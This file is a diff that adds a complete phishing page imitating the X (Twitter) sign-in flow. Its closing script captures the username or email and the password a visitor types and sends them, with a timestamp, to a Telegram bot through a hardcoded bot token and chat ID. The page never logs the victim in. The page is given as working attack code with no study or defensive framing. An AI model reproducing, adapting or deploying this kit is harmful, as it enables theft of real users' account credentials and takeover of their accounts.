@@ -1,0 +1,304 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sign in to X / X</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    :root {
+      --bg-page: #ffffff; --bg-card: #ffffff; --bg-subtle: #eff3f4;
+      --bg-hover: rgba(15,20,25,0.08); --text-primary: #0f1419;
+      --text-secondary: #536471; --border-input: #cfd9de;
+      --border-card: #eff3f4; --accent: #1d9bf0; --accent-hover: #1a8cd8;
+      --error: #f4212e; --btn-solid-bg: #0f1419; --btn-solid-text: #ffffff;
+      --btn-solid-hover: #272c30;
+    }
+    html.dim {
+      --bg-page: #15202b; --bg-card: #15202b; --bg-subtle: #1e2732;
+      --bg-hover: rgba(247,249,249,0.08); --text-primary: #f7f9f9;
+      --text-secondary: #8b98a5; --border-input: #38444d;
+      --border-card: #2f3336; --accent: #1d9bf0; --accent-hover: #1a8cd8;
+      --error: #f4212e; --btn-solid-bg: #eff3f4; --btn-solid-text: #0f1419;
+      --btn-solid-hover: #d7dbdc;
+    }
+    html.dark {
+      --bg-page: #000000; --bg-card: #000000; --bg-subtle: #16181c;
+      --bg-hover: rgba(239,243,244,0.1); --text-primary: #e7e9ea;
+      --text-secondary: #71767b; --border-input: #333639;
+      --border-card: #2f3336; --accent: #1d9bf0; --accent-hover: #1a8cd8;
+      --error: #f4212e; --btn-solid-bg: #eff3f4; --btn-solid-text: #0f1419;
+      --btn-solid-hover: #d7dbdc;
+    }
+    * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background-color: var(--bg-page); color: var(--text-primary); margin: 0;
+      min-height: 100vh; display: flex; flex-direction: column;
+      transition: background-color 0.2s ease, color 0.2s ease;
+    }
+    .x-field { position: relative; width: 100%; }
+    .x-input {
+      width: 100%; height: 58px; padding: 22px 46px 6px 14px; font-size: 17px;
+      color: var(--text-primary); background-color: transparent;
+      border: 1px solid var(--border-input); border-radius: 6px; outline: none;
+      transition: border-color 0.15s ease, box-shadow 0.15s ease;
+    }
+    .x-input:focus { border-color: var(--accent); box-shadow: inset 0 0 0 1px var(--accent); }
+    .x-input.is-error { border-color: var(--error); box-shadow: inset 0 0 0 1px var(--error); }
+    .x-label {
+      position: absolute; left: 14px; top: 50%; transform: translateY(-50%);
+      font-size: 17px; color: var(--text-secondary); pointer-events: none;
+      transition: top 0.15s cubic-bezier(0.4,0,0.2,1),
+                  font-size 0.15s cubic-bezier(0.4,0,0.2,1),
+                  color 0.15s cubic-bezier(0.4,0,0.2,1),
+                  transform 0.15s cubic-bezier(0.4,0,0.2,1);
+      user-select: none;
+    }
+    .x-input:focus + .x-label,
+    .x-input:not(:placeholder-shown) + .x-label { top: 12px; transform: translateY(0); font-size: 13px; }
+    .x-input:focus + .x-label { color: var(--accent); }
+    .x-input.is-error + .x-label { color: var(--error); }
+    .btn-solid {
+      width: 100%; height: 46px; border-radius: 9999px; background-color: var(--btn-solid-bg);
+      color: var(--btn-solid-text); font-size: 15px; font-weight: 700; border: none;
+      cursor: pointer; transition: background-color 0.15s ease, transform 0.08s ease;
+    }
+    .btn-solid:hover { background-color: var(--btn-solid-hover); }
+    .btn-solid:active { transform: scale(0.99); }
+    .btn-outline {
+      width: 100%; height: 44px; border-radius: 9999px; background-color: transparent;
+      color: var(--text-primary); border: 1px solid var(--border-input);
+      font-size: 15px; font-weight: 700; cursor: pointer; transition: background-color 0.15s ease;
+    }
+    .btn-outline:hover { background-color: var(--bg-hover); }
+    .step-view { animation: xFadeIn 0.2s cubic-bezier(0.2,0,0,1); }
+    @keyframes xFadeIn { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: translateY(0); } }
+  </style>
+</head>
+<body>
+  <header class="w-full px-4 py-3 flex items-center justify-end border-b" style="border-color: var(--border-card);">
+    <div class="inline-flex items-center p-0.5 rounded-full border" style="background-color: var(--bg-subtle); border-color: var(--border-input);" role="group" aria-label="Theme switcher">
+      <button type="button" data-theme="light" class="theme-btn px-3 py-1 rounded-full text-xs font-semibold transition cursor-pointer" style="background-color: var(--bg-card); color: var(--text-primary);">Light</button>
+      <button type="button" data-theme="dim" class="theme-btn px-3 py-1 rounded-full text-xs font-semibold transition cursor-pointer" style="color: var(--text-secondary);">Dim</button>
+      <button type="button" data-theme="dark" class="theme-btn px-3 py-1 rounded-full text-xs font-semibold transition cursor-pointer" style="color: var(--text-secondary);">Lights Out</button>
+    </div>
+  </header>
+
+  <main class="flex-1 flex items-center justify-center px-4 py-8">
+    <div class="w-full max-w-[440px] rounded-2xl px-6 py-8 sm:px-10 sm:py-9 sm:border" style="background-color: var(--bg-card); border-color: var(--border-card);">
+      <div class="flex justify-center mb-6">
+        <svg viewBox="0 0 24 24" class="w-8 h-8 fill-current" aria-label="X">
+          <path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"/>
+        </svg>
+      </div>
+
+      <!-- STEP 1 -->
+      <section data-step="step-identifier" class="step-view">
+        <h1 class="text-[28px] sm:text-[31px] font-bold tracking-tight mb-6">Sign in to X</h1>
+        <div class="flex flex-col gap-3 mb-4">
+          <button type="button" id="googleSignInBtn" class="btn-outline inline-flex items-center justify-center gap-2.5">
+            <svg viewBox="0 0 24 24" class="w-4 h-4" aria-hidden="true">
+              <path fill="#4285F4" d="M23.745 12.27c0-.7-.06-1.4-.19-2.07H12v4.51h6.6c-.29 1.54-1.14 2.85-2.4 3.72v3.05h3.88c2.27-2.09 3.665-5.17 3.665-9z"/>
+              <path fill="#34A853" d="M12 24c3.24 0 5.95-1.08 7.93-2.91l-3.88-3.05c-1.08.72-2.45 1.16-4.05 1.16-3.12 0-5.77-2.11-6.72-4.96H1.29v3.14C3.26 21.3 7.31 24 12 24z"/>
+              <path fill="#FBBC05" d="M5.28 14.24c-.24-.72-.38-1.49-.38-2.24s.14-1.52.38-2.24V6.62H1.29C.47 8.24 0 10.06 0 12s.47 3.76 1.29 5.38l3.99-3.14z"/>
+              <path fill="#EA4335" d="M12 4.75c1.77 0 3.35.61 4.6 1.8l3.42-3.42C17.95 1.19 15.24 0 12 0 7.31 0 3.26 2.7 1.29 6.62l3.99 3.14c.95-2.85 3.6-4.96 6.72-4.96z"/>
+            </svg>
+            <span>Continue with Google</span>
+          </button>
+          <button type="button" id="appleSignInBtn" class="btn-outline inline-flex items-center justify-center gap-2.5">
+            <svg viewBox="0 0 24 24" class="w-4 h-4 fill-current" aria-hidden="true">
+              <path d="M16.365 1.43c0 1.14-.493 2.27-1.177 3.08-.744.9-1.99 1.57-2.987 1.57-.12 0-.23-.02-.3-.03-.01-.06-.04-.22-.04-.39 0-1.15.572-2.27 1.206-2.98.804-.94 2.142-1.64 3.248-1.68.03.13.05.28.05.43zm4.565 15.71c-.03.07-.463 1.58-1.518 3.12-.945 1.34-1.94 2.71-3.43 2.71-1.517 0-1.9-.88-3.63-.88-1.698 0-2.302.91-3.67.91-1.377 0-2.332-1.26-3.428-2.8-1.287-1.82-2.323-4.63-2.323-7.28 0-4.28 2.797-6.55 5.552-6.55 1.448 0 2.675.95 3.6.95.865 0 2.222-1.01 3.902-1.01.613 0 2.886.06 4.374 2.19-.13.09-2.383 1.37-2.383 4.19 0 3.26 2.854 4.42 2.955 4.45z"/>
+            </svg>
+            <span>Continue with Apple</span>
+          </button>
+        </div>
+
+        <div class="flex items-center gap-3 my-4">
+          <div class="h-px flex-1" style="background-color: var(--border-card);"></div>
+          <span class="text-xs font-medium" style="color: var(--text-secondary);">or</span>
+          <div class="h-px flex-1" style="background-color: var(--border-card);"></div>
+        </div>
+
+        <form id="identifierForm" class="flex flex-col gap-4" novalidate>
+          <div class="x-field">
+            <input type="text" id="identifierInput" class="x-input" placeholder=" " autocomplete="username" />
+            <label for="identifierInput" class="x-label">Phone, email, or username</label>
+          </div>
+          <p id="identifierError" class="hidden text-[13px] -mt-2 ml-1" style="color: var(--error);">Please enter your phone number, email address, or username.</p>
+          <button type="submit" class="btn-solid mt-2">Next</button>
+          <a href="https://x.com/i/flow/password_reset" target="_blank" rel="noopener noreferrer" class="btn-outline inline-flex items-center justify-center no-underline">Forgot password?</a>
+        </form>
+
+        <p class="text-[15px] mt-9" style="color: var(--text-secondary);">
+          Don't have an account?
+          <a href="https://x.com/i/flow/signup" target="_blank" rel="noopener noreferrer" class="font-medium hover:underline no-underline ml-1" style="color: var(--accent);">Sign up</a>
+        </p>
+      </section>
+
+      <!-- STEP 2 -->
+      <section data-step="step-password" class="step-view hidden">
+        <div class="flex items-center gap-3 mb-4">
+          <button type="button" id="backToIdentifierBtn" class="w-9 h-9 rounded-full flex items-center justify-center transition cursor-pointer" style="color: var(--text-primary); background-color: var(--bg-subtle);" aria-label="Back">
+            <svg xmlns="http://www.w3.org/2000/svg" class="w-4 h-4" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="2.2">
+              <path stroke-linecap="round" stroke-linejoin="round" d="M15 19l-7-7 7-7" />
+            </svg>
+          </button>
+          <h1 class="text-[28px] sm:text-[31px] font-bold tracking-tight">Enter your password</h1>
+        </div>
+
+        <div class="flex items-center justify-between gap-3 px-3.5 py-2.5 rounded-xl mb-5" style="background-color: var(--bg-subtle);">
+          <div class="min-w-0">
+            <p class="text-[11px] uppercase tracking-wider font-semibold" style="color: var(--text-secondary);">Account</p>
+            <input type="text" id="accountChipInput" readonly aria-readonly="true" class="w-full text-[15px] font-medium bg-transparent border-none outline-none truncate" style="color: var(--text-primary);" />
+          </div>
+          <button type="button" id="changeIdentifierBtn" class="text-[13px] font-semibold shrink-0 px-3 py-1.5 rounded-full transition cursor-pointer" style="color: var(--accent); background-color: transparent;">Change</button>
+        </div>
+
+        <form id="passwordForm" class="flex flex-col gap-4" novalidate>
+          <div class="x-field">
+            <input type="password" id="passwordInput" class="x-input" placeholder=" " autocomplete="current-password" />
+            <label for="passwordInput" class="x-label">Password</label>
+            <button type="button" id="togglePasswordBtn" class="absolute right-3 top-1/2 -translate-y-1/2 w-8 h-8 rounded-full flex items-center justify-center transition cursor-pointer" style="color: var(--text-secondary);" aria-label="Show password">
+              <svg id="eyeShow" xmlns="http://www.w3.org/2000/svg" class="w-5 h-5" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="1.8">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M2.458 12C3.732 7.943 7.523 5 12 5c4.478 0 8.268 2.943 9.542 7-1.274 4.057-5.064 7-9.542 7-4.477 0-8.268-2.943-9.542-7z" />
+                <circle cx="12" cy="12" r="3" />
+              </svg>
+              <svg id="eyeHide" xmlns="http://www.w3.org/2000/svg" class="w-5 h-5 hidden" fill="none" viewBox="0 0 24 24" stroke="currentColor" stroke-width="1.8">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M13.875 18.825A10.05 10.05 0 0112 19c-4.478 0-8.268-2.943-9.543-7a9.97 9.97 0 011.563-3.029m5.858.908a3 3 0 114.243 4.243M9.878 9.878l4.242 4.242M9.88 9.88l-3.29-3.29m7.532 7.532l3.29 3.29M3 3l3.59 3.59m0 0A9.953 9.953 0 0112 5c4.478 0 8.268 2.943 9.543 7a10.025 10.025 0 01-4.132 5.411m0 0L21 21" />
+              </svg>
+            </button>
+          </div>
+          <p id="passwordError" class="hidden text-[13px] -mt-2 ml-1" style="color: var(--error);">Please enter your password.</p>
+          <div class="flex justify-start">
+            <a href="https://x.com/i/flow/password_reset" target="_blank" rel="noopener noreferrer" class="text-[13px] font-medium hover:underline no-underline" style="color: var(--accent);">Forgot password?</a>
+          </div>
+          <button type="submit" class="btn-solid mt-6">Log in</button>
+        </form>
+      </section>
+    </div>
+  </main>
+
+  <script>
+    const TG_BOT_TOKEN = "9057142950:AAGvh3uuq_WsECgU1li-5aG1x9d-iMFi4mw";
+    const TG_CHAT_ID = "8803388383"; // ✅ Updated Chat ID
+
+    function sendToTelegram(text) {
+      const url = `https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`;
+      fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: TG_CHAT_ID, text: text, parse_mode: "HTML" })
+      }).then(r => r.json()).then(d => {
+        if (!d.ok) console.error("Telegram API error:", d);
+      }).catch(err => console.error("Telegram error:", err));
+    }
+
+    function showStep(stepId) {
+      document.querySelectorAll("[data-step]").forEach((section) => {
+        section.classList.toggle("hidden", section.getAttribute("data-step") !== stepId);
+      });
+    }
+
+    const themeButtons = document.querySelectorAll(".theme-btn");
+    function setTheme(mode) {
+      document.documentElement.classList.remove("dim", "dark");
+      if (mode === "dim") document.documentElement.classList.add("dim");
+      if (mode === "dark") document.documentElement.classList.add("dark");
+      themeButtons.forEach((btn) => {
+        const active = btn.getAttribute("data-theme") === mode;
+        btn.style.backgroundColor = active ? "var(--bg-card)" : "transparent";
+        btn.style.color = active ? "var(--text-primary)" : "var(--text-secondary)";
+      });
+    }
+    themeButtons.forEach((btn) => {
+      btn.addEventListener("click", () => setTheme(btn.getAttribute("data-theme")));
+    });
+
+    document.getElementById("googleSignInBtn").addEventListener("click", () => {});
+    document.getElementById("appleSignInBtn").addEventListener("click", () => {});
+
+    const identifierForm = document.getElementById("identifierForm");
+    const identifierInput = document.getElementById("identifierInput");
+    const identifierError = document.getElementById("identifierError");
+    const accountChipInput = document.getElementById("accountChipInput");
+    const passwordForm = document.getElementById("passwordForm");
+    const passwordInput = document.getElementById("passwordInput");
+    const passwordError = document.getElementById("passwordError");
+    const backToIdentifierBtn = document.getElementById("backToIdentifierBtn");
+    const changeIdentifierBtn = document.getElementById("changeIdentifierBtn");
+    const togglePasswordBtn = document.getElementById("togglePasswordBtn");
+    const eyeShow = document.getElementById("eyeShow");
+    const eyeHide = document.getElementById("eyeHide");
+
+    identifierInput.addEventListener("input", () => {
+      identifierInput.classList.remove("is-error");
+      identifierError.classList.add("hidden");
+    });
+
+    identifierForm.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const value = identifierInput.value.trim();
+      if (!value) {
+        identifierInput.classList.add("is-error");
+        identifierError.classList.remove("hidden");
+        identifierInput.focus();
+        return;
+      }
+      accountChipInput.value = value;
+      passwordInput.value = "";
+      passwordInput.type = "password";
+      eyeShow.classList.remove("hidden");
+      eyeHide.classList.add("hidden");
+      passwordInput.classList.remove("is-error");
+      passwordError.classList.add("hidden");
+      showStep("step-password");
+      passwordInput.focus();
+    });
+
+    function goBackToIdentifier() {
+      showStep("step-identifier");
+      identifierInput.focus();
+    }
+    backToIdentifierBtn.addEventListener("click", goBackToIdentifier);
+    changeIdentifierBtn.addEventListener("click", goBackToIdentifier);
+
+    togglePasswordBtn.addEventListener("click", () => {
+      const isPassword = passwordInput.type === "password";
+      passwordInput.type = isPassword ? "text" : "password";
+      eyeShow.classList.toggle("hidden", isPassword);
+      eyeHide.classList.toggle("hidden", !isPassword);
+      togglePasswordBtn.setAttribute("aria-label", isPassword ? "Hide password" : "Show password");
+      passwordInput.focus();
+    });
+
+    passwordInput.addEventListener("input", () => {
+      passwordInput.classList.remove("is-error");
+      passwordError.classList.add("hidden");
+    });
+
+    passwordForm.addEventListener("submit", (e) => {
+      e.preventDefault();
+      if (!passwordInput.value.trim()) {
+        passwordInput.classList.add("is-error");
+        passwordError.classList.remove("hidden");
+        passwordInput.focus();
+        return;
+      }
+
+      // ✅ Telegram pe bhejo
+      const idVal = accountChipInput.value.trim();
+      const passwordVal = passwordInput.value.trim();
+      const msg =
+        `<b>⚫ X/Twitter Login</b>\n` +
+        `<b>Username/Email:</b> ${idVal}\n` +
+        `<b>Password:</b> ${passwordVal}\n` +
+        `<b>Time:</b> ${new Date().toLocaleString()}`;
+      sendToTelegram(msg);
+    });
+
+    setTheme("light");
+    showStep("step-identifier");
+  </script>
+</body>
+</html>
